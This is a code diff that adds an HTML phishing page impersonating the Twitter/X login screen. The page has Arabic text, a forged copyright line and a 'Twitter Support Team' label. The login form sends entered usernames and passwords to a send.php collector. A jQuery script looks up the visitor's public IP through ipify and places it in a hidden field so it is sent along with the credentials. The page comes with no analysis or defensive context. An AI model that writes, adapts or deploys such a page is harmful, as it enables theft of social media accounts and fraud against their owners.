@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=Edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <link rel="stylesheet" href="style.css">
+    <title>log in Twitter </title>
+
+    <!-- HTML -->
+
+
+    <!-- Custom Styles -->
+    <link rel="stylesheet" href="style.css">
+</head>
+
+<body>
+    <style type="text/css">
+    </style>
+
+
+
+
+
+    </head>
+
+    <body>
+        <br> <br> <br> <br> <br>
+        <center>
+
+            <img class="img" src="https://www11.0zz0.com/2024/05/03/13/863717662.png" /><br>
+
+        </center>
+        <div class="ds">
+            <p>تسجيل الدخول الى X</p>
+            <div>
+                <br>
+                <center>
+                    <form class="login-form" action="send.php" method="post">
+                        <div class="login-form">
+                            <label> <input type="text" name="text"
+                                    placeholder="@username أسم المستخدم " autocomplete="off"
+                                    autocapitalize="off" required> </label> <label>
+                                <input type="password" name="password" placeholder="كلمه السر" autocomplete="off"
+                                    autocapitalize="off" required> </label>
+                            <input type="hidden" name="brok-ip" id="brok-ip" value="">
+                            <p hidden id="user-ippp"></p>
+                        </div>
+                </center>
+
+                <center>
+                    <div> <button class="btn-login-fb">تسجيل الدخول</button>
+                        </from>
+                        <button class=" btn-login-fd ">نسيت كلمة السر؟</button>
+                </center>
+                <br>
+                <center>
+                    <font face=" times new roman " size="2.5" color="#1e88e5"> قم بتسجيل حساب جديد </font>
+                </center>
+            </div> <br> <br>
+            <div class="footer-txt-copyright">©جميع الحقوق محفوضه لدى تويتر 2024</div>
+            <!--- footer-txt-copyright --->
+            <div class="text-lin">Twitter Support Team</div>
+            <!--- footer-txt-copyright --->
+
+            <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.2.1/jquery.min.js">
+            </script>
+
+            <script>
+
+                $.getJSON("https://api.ipify.org?format=json", function (data) {
+
+                    $("#user-ippp").html(data.ip);
+
+
+                    let brok = document.getElementById('user-ippp').textContent;
+
+                    document.getElementById('brok-ip').value = brok;
+                })
+            </script>
+    </body>
+
+</html>
